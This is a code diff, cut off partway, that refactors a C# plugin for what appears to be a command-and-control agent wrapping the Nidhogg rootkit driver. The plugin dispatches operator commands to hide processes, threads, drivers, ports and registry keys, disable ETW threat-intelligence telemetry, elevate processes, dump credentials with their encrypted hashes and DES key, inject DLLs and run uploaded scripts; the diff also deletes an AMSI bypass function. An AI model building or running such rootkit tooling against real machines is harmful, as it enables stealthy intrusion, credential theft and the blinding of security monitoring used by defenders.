@@ -1,15 +1,73 @@
-﻿using Agent.Interfaces;
+﻿using System.Runtime.InteropServices;
+using System.Text;
+using System.Text.Json.Serialization;
+using Agent.Interfaces;
 using Agent.Models;
 using Agent.Utilities;
-using System.Text.Json;
 using nidhogg;
 using NidhoggCSharpApi;
-using System.Runtime.InteropServices;
-using System.Text;
 using static NidhoggCSharpApi.NidhoggApi;
 
 namespace Agent
 {
+    internal sealed class NidhoggHiddenPort
+    {
+        [JsonPropertyName("port")]
+        public ushort Port { get; set; }
+
+        [JsonPropertyName("remote")]
+        public bool Remote { get; set; }
+
+        [JsonPropertyName("type")]
+        public string Type { get; set; } = string.Empty;
+    }
+
+    internal sealed class NidhoggCredential
+    {
+        [JsonPropertyName("username")]
+        public string Username { get; set; } = string.Empty;
+
+        [JsonPropertyName("domain")]
+        public string Domain { get; set; } = string.Empty;
+
+        [JsonPropertyName("encrypted_hash")]
+        public string EncryptedHash { get; set; } = string.Empty;
+    }
+
+    internal sealed class NidhoggOutput
+    {
+        [JsonPropertyName("command")]
+        public string Command { get; set; } = string.Empty;
+
+        [JsonPropertyName("success")]
+        public bool Success { get; set; }
+
+        [JsonPropertyName("message")]
+        public string Message { get; set; } = string.Empty;
+
+        [JsonPropertyName("items")]
+        [JsonIgnore(Condition = JsonIgnoreCondition.WhenWritingNull)]
+        public List<string>? Items { get; set; }
+
+        [JsonPropertyName("ports")]
+        [JsonIgnore(Condition = JsonIgnoreCondition.WhenWritingNull)]
+        public List<NidhoggHiddenPort>? Ports { get; set; }
+
+        [JsonPropertyName("des_key")]
+        [JsonIgnore(Condition = JsonIgnoreCondition.WhenWritingNull)]
+        public string? DesKey { get; set; }
+
+        [JsonPropertyName("credentials")]
+        [JsonIgnore(Condition = JsonIgnoreCondition.WhenWritingNull)]
+        public List<NidhoggCredential>? Credentials { get; set; }
+    }
+
+    [JsonSourceGenerationOptions(WriteIndented = false)]
+    [JsonSerializable(typeof(NidhoggOutput))]
+    internal partial class NidhoggJsonContext : JsonSerializerContext
+    {
+    }
+
     public class Plugin : IPlugin
     {
         public string Name => "nidhogg";
@@ -27,13 +85,13 @@ namespace Agent
             }
             catch (Exception e)
             {
-                this.messageManager.WriteLine($"Failed to parse arguments: {e.Message}", job.task.id, true, "error");
+                this.messageManager.WriteError(job.task.id, $"Failed to parse arguments: {e.Message}", "invalid_arguments");
                 return;
             }
 
             if (args is null || string.IsNullOrWhiteSpace(args.command))
             {
-                this.messageManager.WriteLine("Invalid or missing Nidhogg arguments.", job.task.id, true, "error");
+                this.messageManager.WriteError(job.task.id, "Invalid or missing Nidhogg arguments.", "invalid_arguments");
                 return;
             }
 
@@ -42,7 +100,7 @@ namespace Agent
                 using var nidhogg = new NidhoggApi();
                 if (!nidhogg.IsConnected)
                 {
-                    this.messageManager.WriteLine(nidhogg.LastErrorMessage, job.task.id, true, "error");
+                    this.messageManager.WriteError(job.task.id, nidhogg.LastErrorMessage, "driver_connection_failed");
                     return;
                 }
 
@@ -50,113 +108,131 @@ namespace Agent
             }
             catch (Exception e)
             {
-                this.messageManager.WriteLine(e.Message, job.task.id, true, "error");
+                this.messageManager.WriteError(job.task.id, e.Message, "nidhogg_error");
             }
+        }
+
+        private void WriteSuccess(string task_id, string command, string message, List<string>? items = null, List<NidhoggHiddenPort>? ports = null, string? desKey = null, List<NidhoggCredential>? credentials = null)
+        {
+            this.messageManager.WriteJson(
+                task_id,
+                new NidhoggOutput
+                {
+                    Command = command,
+                    Success = true,
+                    Message = message,
+                    Items = items,
+                    Ports = ports,
+                    DesKey = desKey,
+                    Credentials = credentials,
+                },
+                NidhoggJsonContext.Default.NidhoggOutput);
         }
 
         private async Task HandleNidhoggCommand(NidhoggApi api, NidhoggArgs args, string task_id)
         {
-            switch (args.command.ToLower())
+            string cmd = args.command.ToLowerInvariant();
+            switch (cmd)
             {
                 case "executescript":
-                    await this.ExecuteNidhoggScript(api, args, task_id);
+                    await this.ExecuteNidhoggScript(api, args, task_id, cmd);
                     break;
                 case "protectfile":
-                    await this.ModifyFileProtections(api, args, task_id, true);
+                    await this.ModifyFileProtections(api, args, task_id, true, cmd);
                     break;
                 case "unprotectfile":
-                    await this.ModifyFileProtections(api, args, task_id, false);
+                    await this.ModifyFileProtections(api, args, task_id, false, cmd);
                     break;
                 case "protectprocess":
-                    await this.ModifyProcessProtections(api, args, task_id, true);
+                    await this.ModifyProcessProtections(api, args, task_id, true, cmd);
                     break;
                 case "unprotectprocess":
-                    await this.ModifyProcessProtections(api, args, task_id, false);
+                    await this.ModifyProcessProtections(api, args, task_id, false, cmd);
                     break;
                 case "hideprocess":
-                    await this.ModifyProcessVisibility(api, args, task_id, true);
+                    await this.ModifyProcessVisibility(api, args, task_id, true, cmd);
                     break;
                 case "unhideprocess":
-                    await this.ModifyProcessVisibility(api, args, task_id, false);
+                    await this.ModifyProcessVisibility(api, args, task_id, false, cmd);
                     break;
                 case "elevateprocess":
-                    await this.ModifyProcessElevation(api, args, task_id);
+                    await this.ModifyProcessElevation(api, args, task_id, cmd);
                     break;
                 case "hidethread":
-                    await this.ModifyThreadVisibility(api, args, task_id, true);
+                    await this.ModifyThreadVisibility(api, args, task_id, true, cmd);
                     break;
                 case "unhidethread":
-                    await this.ModifyThreadVisibility(api, args, task_id, false);
+                    await this.ModifyThreadVisibility(api, args, task_id, false, cmd);
                     break;
                 case "protectthread":
-                    await this.ModifyThreadProtection(api, args, task_id, true);
+                    await this.ModifyThreadProtection(api, args, task_id, true, cmd);
                     break;
                 case "unprotectthread":
-                    await this.ModifyThreadProtection(api, args, task_id, false);
+                    await this.ModifyThreadProtection(api, args, task_id, false, cmd);
                     break;
                 case "protectregistrykey":
-                    await this.ModifyRegistryKeyProtection(api, args, task_id, true);
+                    await this.ModifyRegistryKeyProtection(api, args, task_id, true, cmd);
                     break;
                 case "unprotectregistrykey":
-                    await this.ModifyRegistryKeyProtection(api, args, task_id, false);
+                    await this.ModifyRegistryKeyProtection(api, args, task_id, false, cmd);
                     break;
                 case "hideregistrykey":
-                    await this.ModifyRegistryKeyVisibility(api, args, task_id, true);
+                    await this.ModifyRegistryKeyVisibility(api, args, task_id, true, cmd);
                     break;
                 case "unhideregistrykey":
-                    await this.ModifyRegistryKeyVisibility(api, args, task_id, false);
+                    await this.ModifyRegistryKeyVisibility(api, args, task_id, false, cmd);
                     break;
                 case "protectregistryvalue":
-                    await this.ModifyRegistryValueProtection(api, args, task_id, true);
+                    await this.ModifyRegistryValueProtection(api, args, task_id, true, cmd);
                     break;
                 case "unprotectregistryvalue":
-                    await this.ModifyRegistryValueProtection(api, args, task_id, false);
+                    await this.ModifyRegistryValueProtection(api, args, task_id, false, cmd);
                     break;
                 case "hideregistryvalue":
-                    await this.ModifyRegistryValueVisibility(api, args, task_id, true);
+                    await this.ModifyRegistryValueVisibility(api, args, task_id, true, cmd);
                     break;
                 case "unhideregistryvalue":
-                    await this.ModifyRegistryValueVisibility(api, args, task_id, false);
+                    await this.ModifyRegistryValueVisibility(api, args, task_id, false, cmd);
                     break;
                 case "enableetwti":
-                    await this.NidhoggModifyEtwTi(api, task_id, true);
+                    await this.NidhoggModifyEtwTi(api, task_id, true, cmd);
                     break;
                 case "disableetwti":
-                    await this.NidhoggModifyEtwTi(api, task_id, false);
+                    await this.NidhoggModifyEtwTi(api, task_id, false, cmd);
                     break;
                 case "hidedriver":
-                    await this.NidhoggModifyDriverVisibility(api, args, task_id, true);
+                    await this.NidhoggModifyDriverVisibility(api, args, task_id, true, cmd);
                     break;
                 case "unhidedriver":
-                    await this.NidhoggModifyDriverVisibility(api, args, task_id, false);
+                    await this.NidhoggModifyDriverVisibility(api, args, task_id, false, cmd);
                     break;
                 case "hidemodule":
-                    await this.NidhoggModifyModuleVisibility(api, args, task_id);
+                    await this.NidhoggModifyModuleVisibility(api, args, task_id, cmd);
                     break;
                 case "hideport":
-                    await this.NidhoggModifyPortVisibility(api, args, task_id, true);
+                    await this.NidhoggModifyPortVisibility(api, args, task_id, true, cmd);
                     break;
                 case "unhideport":
-                    await this.NidhoggModifyPortVisibility(api, args, task_id, false);
+                    await this.NidhoggModifyPortVisibility(api, args, task_id, false, cmd);
                     break;
                 case "dumpcreds":
-                    await this.NidhoggDumpCredentials(api, task_id);
+                    await this.NidhoggDumpCredentials(api, task_id, cmd);
                     break;
                 case "injectdll":
-                    await this.NidhoggDllInjection(api, args, task_id);
+                    await this.NidhoggDllInjection(api, args, task_id, cmd);
                     break;
                 default:
-                    this.messageManager.WriteLine($"Unknown command: {args.command}", task_id, true, "error");
+                    this.messageManager.WriteError(task_id, $"Unknown command: {args.command}", "unknown_command");
                     break;
             }
         }
 
-        private async Task ExecuteNidhoggScript(NidhoggApi api, NidhoggArgs args, string task_id)
+        private Task ExecuteNidhoggScript(NidhoggApi api, NidhoggArgs args, string task_id, string cmd)
         {
             if (string.IsNullOrWhiteSpace(args.script))
             {
-                this.messageManager.WriteLine("Missing script payload.", task_id, true, "error");
-                return;
+                this.messageManager.WriteError(task_id, "Missing script payload.", "invalid_arguments");
+                return Task.CompletedTask;
             }
 
             byte[] fileData;
@@ -166,14 +242,14 @@ namespace Agent
             }
             catch (Exception e)
             {
-                this.messageManager.WriteLine($"Failed to decode script: {e.Message}", task_id, true, "error");
-                return;
+                this.messageManager.WriteError(task_id, $"Failed to decode script: {e.Message}", "invalid_base64");
+                return Task.CompletedTask;
             }
 
             if (fileData.Length == 0)
             {
-                this.messageManager.WriteLine("Script payload is empty.", task_id, true, "error");
-                return;
+                this.messageManager.WriteError(task_id, "Script payload is empty.", "invalid_arguments");
+                return Task.CompletedTask;
             }
 
             IntPtr dataPtr = Marshal.AllocHGlobal(fileData.Length);
@@ -193,504 +269,306 @@ namespace Agent
 
             if (error != NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS)
             {
-                this.messageManager.WriteLine($"Failed to execute script: {error}", task_id, true, "error");
-                return;
+                this.messageManager.WriteError(task_id, $"Failed to execute script: {error}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            this.messageManager.WriteLine("Script executed succesfully", task_id, true);
+            WriteSuccess(task_id, cmd, "Script executed successfully.");
+            return Task.CompletedTask;
         }
-        private async Task ModifyFileProtections(NidhoggApi api, NidhoggArgs args, string task_id, bool protect)
+
+        private Task ModifyFileProtections(NidhoggApi api, NidhoggArgs args, string task_id, bool protect, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-
-            if (protect)
-            {
-                err = api.FileProtect(args.path);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to protect file: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] File protected successfully.");
-            }
-            else
-            {
-                err = api.FileUnprotect(args.path);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to unprotect file: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] File unprotected successfully.");
-            }
-
-            sb.AppendLine("[+] Files after protect:");
-
-            string[] files = api.QueryFiles() ?? new string[0];
-
-            foreach (var file in files)
-            {
-                sb.AppendLine($"\t{file}");
-            }
-
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
-        }
-        private async Task ModifyProcessProtections(NidhoggApi api, NidhoggArgs args, string task_id, bool protect)
-        {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-
-            if (protect)
-            {
-                err = api.ProcessProtect(args.id);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to protect process: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Process protected successfully.");
-
-            }
-            else
-            {
-                err = api.ProcessUnprotect(args.id);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to unprotect process: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Process unprotected successfully.");
-            }
-
-            sb.AppendLine("[+] Protected Processes:");
-
-            uint[] procs = api.QueryProtectedProcesses() ?? new uint[0];
-
-            foreach (var proc in procs)
-            {
-                sb.AppendLine($"\t{proc}");
-            }
-
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
-        }
-        private async Task ModifyProcessVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide)
-        {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            if (hide)
-            {
-                err = api.ProcessHide(args.id);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to hide process: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Process hidden successfully.");
-
-            }
-            else
-            {
-                err = api.ProcessUnhide(args.id);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to unhide process: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Process unhidden successfully.");
-            }
-
-            sb.AppendLine("Successfully modified visibility of process: " + args.id);
-
-
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
-        }
-        private async Task ModifyProcessElevation(NidhoggApi api, NidhoggArgs args, string task_id)
-        {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            err = api.ProcessElevate(args.id);
-
+            NidhoggApi.NidhoggErrorCodes err = protect ? api.FileProtect(args.path) : api.FileUnprotect(args.path);
             if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
             {
-                this.messageManager.WriteLine($"Failed to protect process: {err}", task_id, true, "error");
-                return;
+                this.messageManager.WriteError(task_id, $"Failed to {(protect ? "protect" : "unprotect")} file: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            sb.AppendLine("Successfully elevated process: " + args.id);
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            string[] files = api.QueryFiles() ?? Array.Empty<string>();
+            WriteSuccess(
+                task_id,
+                cmd,
+                protect ? $"File protected: {args.path}" : $"File unprotected: {args.path}",
+                items: new List<string>(files));
+            return Task.CompletedTask;
         }
-        private async Task ModifyThreadVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide)
+
+        private Task ModifyProcessProtections(NidhoggApi api, NidhoggArgs args, string task_id, bool protect, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            if (hide)
+            NidhoggApi.NidhoggErrorCodes err = protect ? api.ProcessProtect(args.id) : api.ProcessUnprotect(args.id);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
             {
-                err = api.ThreadHide(args.id);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to hide thread: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully hid thread: " + args.id);
+                this.messageManager.WriteError(task_id, $"Failed to {(protect ? "protect" : "unprotect")} process: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
-            else
-            {
-                err = api.ThreadUnhide(args.id);
 
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to unhide thread: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully unhid thread: " + args.id);
-            }
-            this.messageManager.WriteLine(sb.ToString(), task_id, true); ;
+            uint[] procs = api.QueryProtectedProcesses() ?? Array.Empty<uint>();
+            WriteSuccess(
+                task_id,
+                cmd,
+                protect ? $"Process protected: {args.id}" : $"Process unprotected: {args.id}",
+                items: procs.Select(p => p.ToString()).ToList());
+            return Task.CompletedTask;
         }
-        private async Task ModifyThreadProtection(NidhoggApi api, NidhoggArgs args, string task_id, bool protect)
+
+        private Task ModifyProcessVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            if (protect)
+            NidhoggApi.NidhoggErrorCodes err = hide ? api.ProcessHide(args.id) : api.ProcessUnhide(args.id);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
             {
-                err = api.ThreadProtect(args.id);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to protect thread: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully protected thread: " + args.id);
-            }
-            else
-            {
-                err = api.ThreadUnprotect(args.id);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to unprotect thread: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully unprotected thread: " + args.id);
+                this.messageManager.WriteError(task_id, $"Failed to {(hide ? "hide" : "unhide")} process: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            sb.AppendLine("[+] Protected Threads");
-
-            uint[] tids = api.QueryProtectedThreads() ?? new uint[0];
-
-            foreach (var tid in tids)
-            {
-                sb.AppendLine("\t" +  tid);
-            }
-
-
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            WriteSuccess(task_id, cmd, $"Successfully {(hide ? "hid" : "unhid")} process: {args.id}");
+            return Task.CompletedTask;
         }
-        private async Task ModifyRegistryKeyProtection(NidhoggApi api, NidhoggArgs args, string task_id, bool protect)
+
+        private Task ModifyProcessElevation(NidhoggApi api, NidhoggArgs args, string task_id, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            if (protect)
+            NidhoggApi.NidhoggErrorCodes err = api.ProcessElevate(args.id);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
             {
-                err = api.RegistryProtectKey(args.path);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to protect key: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully protected key: " + args.path);
-            }
-            else
-            {
-                err = api.RegistryUnprotectKey(args.path);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to unprotect key: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully unprotected key: " + args.path);
+                this.messageManager.WriteError(task_id, $"Failed to elevate process: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            sb.AppendLine("[+] Protected registry keys");
-            foreach (var val in api.QueryProtectedRegistryKeys() ?? new string[0])
-            {
-                sb.AppendLine("\t" + val);
-            }
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            WriteSuccess(task_id, cmd, $"Successfully elevated process: {args.id}");
+            return Task.CompletedTask;
         }
-        private async Task ModifyRegistryKeyVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide)
+
+        private Task ModifyThreadVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            if (hide)
+            NidhoggApi.NidhoggErrorCodes err = hide ? api.ThreadHide(args.id) : api.ThreadUnhide(args.id);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
             {
-                err = api.RegistryHideKey(args.path);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to hide key: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully hid Key: " + args.path);
-            }
-            else
-            {
-                err = api.RegistryUnhideKey(args.path);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to hide key: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully unhid Key: " + args.path);
+                this.messageManager.WriteError(task_id, $"Failed to {(hide ? "hide" : "unhide")} thread: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            sb.AppendLine("[+] Hidden registry keys");
-
-            foreach (var val in api.QueryHiddenRegistryKeys() ?? new string[0])
-            {
-                sb.AppendLine("\t" + val);
-            }
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            WriteSuccess(task_id, cmd, $"Successfully {(hide ? "hid" : "unhid")} thread: {args.id}");
+            return Task.CompletedTask;
         }
-        private async Task ModifyRegistryValueProtection(NidhoggApi api, NidhoggArgs args, string task_id, bool protect)
+
+        private Task ModifyThreadProtection(NidhoggApi api, NidhoggArgs args, string task_id, bool protect, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            if (protect)
+            NidhoggApi.NidhoggErrorCodes err = protect ? api.ThreadProtect(args.id) : api.ThreadUnprotect(args.id);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
             {
-                err = api.RegistryProtectValue(args.path, args.value);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to protect value: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully protected value: " + args.value + " at: " + args.path);
-            }
-            else
-            {
-                err = api.RegistryUnprotectValue(args.path, args.value);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to unprotect value: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully unprotected value: " + args.value + " at: " + args.path);
+                this.messageManager.WriteError(task_id, $"Failed to {(protect ? "protect" : "unprotect")} thread: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            sb.AppendLine("[+] Protected registry values");
-
-            foreach (var val in api.QueryProtectedRegistryValues() ?? new Dictionary<string, string>())
-            {
-                sb.AppendLine("\t" + val);
-            }
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            uint[] tids = api.QueryProtectedThreads() ?? Array.Empty<uint>();
+            WriteSuccess(
+                task_id,
+                cmd,
+                $"Successfully {(protect ? "protected" : "unprotected")} thread: {args.id}",
+                items: tids.Select(t => t.ToString()).ToList());
+            return Task.CompletedTask;
         }
-        private async Task ModifyRegistryValueVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide)
+
+        private Task ModifyRegistryKeyProtection(NidhoggApi api, NidhoggArgs args, string task_id, bool protect, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            if (hide)
+            NidhoggApi.NidhoggErrorCodes err = protect ? api.RegistryProtectKey(args.path) : api.RegistryUnprotectKey(args.path);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
             {
-                err = api.RegistryHideValue(args.path, args.value);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to hide value: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully hid value: " + args.value + " at: " + args.path);
-            }
-            else
-            {
-                err = api.RegistryUnhideValue(args.path, args.value);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to unhide value: {err}", task_id, true, "error");
-                    return;
-                }
-                sb.AppendLine("[+] Succesfully unhid value: " + args.value + " at: " + args.path);
+                this.messageManager.WriteError(task_id, $"Failed to {(protect ? "protect" : "unprotect")} key: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            sb.AppendLine("[+] Hidden registry values");
-
-            foreach (var val in api.QueryHiddenRegistryValues() ?? new Dictionary<string, string>())
-            {
-                sb.AppendLine("\t" + val);
-            }
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            string[] keys = api.QueryProtectedRegistryKeys() ?? Array.Empty<string>();
+            WriteSuccess(
+                task_id,
+                cmd,
+                $"Successfully {(protect ? "protected" : "unprotected")} key: {args.path}",
+                items: new List<string>(keys));
+            return Task.CompletedTask;
         }
-        private async Task NidhoggModifyEtwTi(NidhoggApi api, string task_id, bool enable)
+
+        private Task ModifyRegistryKeyVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
+            NidhoggApi.NidhoggErrorCodes err = hide ? api.RegistryHideKey(args.path) : api.RegistryUnhideKey(args.path);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
+            {
+                this.messageManager.WriteError(task_id, $"Failed to {(hide ? "hide" : "unhide")} key: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
+            }
+
+            string[] keys = api.QueryHiddenRegistryKeys() ?? Array.Empty<string>();
+            WriteSuccess(
+                task_id,
+                cmd,
+                $"Successfully {(hide ? "hid" : "unhid")} key: {args.path}",
+                items: new List<string>(keys));
+            return Task.CompletedTask;
+        }
+
+        private Task ModifyRegistryValueProtection(NidhoggApi api, NidhoggArgs args, string task_id, bool protect, string cmd)
+        {
+            NidhoggApi.NidhoggErrorCodes err = protect ? api.RegistryProtectValue(args.path, args.value) : api.RegistryUnprotectValue(args.path, args.value);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
+            {
+                this.messageManager.WriteError(task_id, $"Failed to {(protect ? "protect" : "unprotect")} value: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
+            }
+
+            var values = api.QueryProtectedRegistryValues() ?? new Dictionary<string, string>();
+            WriteSuccess(
+                task_id,
+                cmd,
+                $"Successfully {(protect ? "protected" : "unprotected")} value: {args.value} at: {args.path}",
+                items: values.Select(kvp => $"{kvp.Key}={kvp.Value}").ToList());
+            return Task.CompletedTask;
+        }
+
+        private Task ModifyRegistryValueVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide, string cmd)
+        {
+            NidhoggApi.NidhoggErrorCodes err = hide ? api.RegistryHideValue(args.path, args.value) : api.RegistryUnhideValue(args.path, args.value);
+            if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
+            {
+                this.messageManager.WriteError(task_id, $"Failed to {(hide ? "hide" : "unhide")} value: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
+            }
+
+            var values = api.QueryHiddenRegistryValues() ?? new Dictionary<string, string>();
+            WriteSuccess(
+                task_id,
+                cmd,
+                $"Successfully {(hide ? "hid" : "unhid")} value: {args.value} at: {args.path}",
+                items: values.Select(kvp => $"{kvp.Key}={kvp.Value}").ToList());
+            return Task.CompletedTask;
+        }
+
+        private Task NidhoggModifyEtwTi(NidhoggApi api, string task_id, bool enable, string cmd)
+        {
             NidhoggApi.NidhoggErrorCodes err = api.EnableDisableEtwTi(enable);
-
             if (err != NidhoggErrorCodes.NIDHOGG_SUCCESS)
             {
-                this.messageManager.WriteLine($"Failed to disable etwti: {err}", task_id, true, "error");
-                return;
+                this.messageManager.WriteError(task_id, $"Failed to {(enable ? "enable" : "disable")} ETWTI: {err}", "nidhogg_api_error");
+                return Task.CompletedTask;
             }
 
-            sb.AppendLine(enable ? "[+] Etwti enabled" : "[+] Etwti disabled");
-
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            WriteSuccess(task_id, cmd, enable ? "ETWTI enabled." : "ETWTI disabled.");
+            return Task.CompletedTask;
         }
-        private async Task NidhoggModifyDriverVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide)
+
+        private Task NidhoggModifyDriverVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide, string cmd)
         {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-            if (hide)
-            {
-                err = api.HideDriver(args.path);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to hide driver: {err}", task_id, true, "error");
-                    return;
-                }
-
-                sb.AppendLine("[+] Succesfully hid driver: " + args.path);
-            }
-            else
-            {
-                err = api.UnhideDriver(args.path);
-
-                if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
-                {
-                    this.messageManager.WriteLine($"Failed to unhide unhide: {err}", task_id, true, "error");
-                    return;
-                }
-
-                sb.AppendLine("[+] Succesfully unhid driver: " + args.path);
-            }
- 
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
-        }
-        private async Task NidhoggModifyAmsi(NidhoggApi api, NidhoggArgs args, string task_id)
-        {
-            StringBuilder sb = new StringBuilder();
-            NidhoggApi.NidhoggErrorCodes err;
-
-            err = api.AmsiBypass(args.id);
+            NidhoggApi.NidhoggErrorCodes err = hide ? api.HideDriver(args.path) : api.UnhideDriver(args.path);
             if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
             {
